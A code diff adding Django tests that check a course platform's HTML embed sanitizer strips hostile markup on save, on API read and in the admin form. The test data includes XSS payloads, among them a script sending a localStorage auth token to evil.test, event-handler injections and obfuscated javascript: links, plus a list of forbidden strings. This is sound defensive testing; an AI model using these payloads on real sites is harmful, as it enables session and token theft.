@@ -5,6 +5,8 @@ from rest_framework import status
 from rest_framework.test import APITestCase
 
 from cohorts.models import Cohort, PricingPlan
+from curriculum.admin import HTMLEmbedInlineForm
+from curriculum.embed_sanitizer import sanitize_embed_html
 from curriculum.models import (
     HTMLEmbed,
     Lesson,
@@ -320,3 +322,51 @@ class CurriculumModelsAndViewsTests(APITestCase):
         )
         self.assertEqual(upvote_res.status_code, status.HTTP_200_OK)
         self.assertTrue(upvote_res.data["upvoted"])
+
+    def test_html_embed_sanitizes_malicious_payloads_on_save_and_read(self):
+        legit = HTMLEmbed.objects.create(
+            lesson=self.lesson_preview,
+            title="Loom Demo",
+            embed_html='<iframe src="https://www.loom.com/embed/abc123" allowfullscreen style="width: 100%;"></iframe>',
+            order=1,
+        )
+        self.assertIn('src="https://www.loom.com/embed/abc123"', legit.embed_html)
+        self.assertIn("allowfullscreen", legit.embed_html)
+
+        malicious = HTMLEmbed.objects.create(
+            lesson=self.lesson_preview,
+            title="Malicious",
+            embed_html=(
+                '<script>fetch("https://evil.test?t="+localStorage.getItem("auth_token"))</script>'
+                '<svg onload="alert(document.cookie)"><script>alert(1)</script></svg>'
+                '<img src="https://example.com/ok.png" onerror="alert(1)">'
+                '<iframe src="javascript:alert(1)" srcdoc="<script>alert(1)</script>" '
+                'sandbox="allow-same-origin" onload="alert(1)"></iframe>'
+                '<a href="java&#x09;script:alert(1)" target="_blank">click</a>'
+                '<div style="position: fixed; background: u\\72l(https://evil.test/bg.png)">hi</div>'
+                '<!-- comment -->'
+            ),
+            order=2,
+        )
+        for forbidden in ("<script", "<svg", "onerror", "onload", "javascript:", "srcdoc", "allow-same-origin", "position: fixed", "\\72", "<!--"):
+            self.assertNotIn(forbidden, malicious.embed_html.lower())
+        self.assertIn('<img src="https://example.com/ok.png">', malicious.embed_html)
+
+        HTMLEmbed.objects.filter(pk=malicious.pk).update(
+            embed_html='<p>Safe</p><script>alert(document.cookie)</script><img src="https://example.com/a.png" onerror="alert(1)">'
+        )
+        self.client.force_authenticate(user=self.user)
+        res = self.client.get(reverse("lesson-detail", args=[self.cohort.slug, self.lesson_preview.id]))
+        self.assertEqual(res.status_code, status.HTTP_200_OK)
+        served = {e["id"]: e["embedHtml"] for e in res.data["lesson"]["embeds"]}[malicious.id]
+        self.assertIn("<p>Safe</p>", served)
+        self.assertNotIn("<script", served.lower())
+        self.assertNotIn("onerror", served.lower())
+
+    def test_html_embed_admin_form_and_blank_link_rel(self):
+        form = HTMLEmbedInlineForm(
+            data={"lesson": self.lesson_preview.id, "title": "Bad", "embed_html": "<script>alert(1)</script>", "order": 1}
+        )
+        self.assertFalse(form.is_valid())
+        self.assertIn("embed_html", form.errors)
+        self.assertIn('rel="noopener noreferrer"', sanitize_embed_html('<a href="https://example.com" target="_blank">Docs</a>'))
